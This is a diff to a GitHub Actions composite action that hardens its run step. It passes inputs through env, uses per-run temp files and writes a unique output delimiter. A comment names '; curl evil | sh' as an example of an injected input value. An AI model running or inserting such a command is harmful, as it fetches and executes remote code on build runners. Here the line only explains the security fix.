@@ -44,10 +44,14 @@ runs:
     - name: Install Trial
       shell: bash
       working-directory: ${{ github.action_path }}/tooling
-      run: npm ci --silent
+      run: npm ci --silent --no-audit --no-fund
 
     # Runs against the caller's checkout, so experiments/ and the source scan
     # come from their repository, not from this action.
+    #
+    # Every input is passed through `env`, never interpolated into the script.
+    # `${{ inputs.protocol }}` inside `run:` would let a value like
+    # `; curl evil | sh` execute on the runner.
     - name: Run
       id: run
       shell: bash
@@ -57,27 +61,57 @@ runs:
         FLAGSMITH_API_KEY: ${{ inputs.api-key }}
         TRIAL_ENVIRONMENT_KEY: ${{ inputs.environment-key }}
         TRIAL_PROJECT: ${{ inputs.project-id }}
+        TRIAL_COMMAND: ${{ inputs.command }}
+        TRIAL_PROTOCOL: ${{ inputs.protocol }}
         NO_COLOR: '1'
       run: |
-        set -o pipefail
-        protocol_arg=""
-        if [ -n "${{ inputs.protocol }}" ]; then
-          protocol_arg="${{ inputs.protocol }}"
-        fi
+        set -euo pipefail
 
-        case "${{ inputs.command }}" in
-          plan)
-            node "${{ github.action_path }}/tooling/src/cli.ts" plan $protocol_arg --json | tee /tmp/trial.json
-            echo "result=$(cat /tmp/trial.json)" >> "$GITHUB_OUTPUT"
-            ;;
-          check)
-            # --check never prompts and never writes. A non-zero exit is the
-            # verdict, so it propagates to the step.
-            node "${{ github.action_path }}/tooling/src/cli.ts" promote --check --json | tee /tmp/trial.json
-            echo "result=$(cat /tmp/trial.json)" >> "$GITHUB_OUTPUT"
-            ;;
+        case "${TRIAL_COMMAND:-}" in
+          plan)  args=(plan) ;;
+          check) args=(promote --check) ;;
           *)
-            echo "unknown command: ${{ inputs.command }} (expected plan or check)" >&2
+            echo "unknown command: ${TRIAL_COMMAND:-<empty>} (expected plan or check)" >&2
             exit 2
             ;;
         esac
+
+        if [ -n "${TRIAL_PROTOCOL:-}" ]; then
+          args+=("$TRIAL_PROTOCOL")
+        fi
+
+        # A per-run file: /tmp is shared between jobs on a runner.
+        out="$(mktemp "${RUNNER_TEMP:-/tmp}/trial.XXXXXX.json")"
+        err="$(mktemp "${RUNNER_TEMP:-/tmp}/trial.XXXXXX.err")"
+
+        # Capture both streams so the verdict is printed even when the command
+        # exits non-zero, without losing the exit code.
+        status=0
+        node "${{ github.action_path }}/tooling/src/cli.ts" "${args[@]}" --json \
+          >"$out" 2>"$err" || status=$?
+
+        cat "$out"
+        if [ -s "$err" ]; then
+          echo "--- stderr ---" >&2
+          cat "$err" >&2
+        fi
+
+        # If the CLI died before printing a verdict, still emit valid JSON so a
+        # downstream step can branch on it instead of parsing an empty string.
+        if [ ! -s "$out" ]; then
+          printf '{"promotable":false,"ok":false,"reasons":["trial produced no verdict; see the step log"]}\n' > "$out"
+          cat "$out"
+        fi
+
+        # The delimiter must be unique: a protocol path or error message could
+        # theoretically contain a fixed marker and truncate the output.
+        if [ -n "${GITHUB_OUTPUT:-}" ]; then
+          delimiter="TRIAL_JSON_$(date +%s%N)_$RANDOM"
+          {
+            echo "result<<$delimiter"
+            cat "$out"
+            echo "$delimiter"
+          } >> "$GITHUB_OUTPUT"
+        fi
+
+        exit "$status"
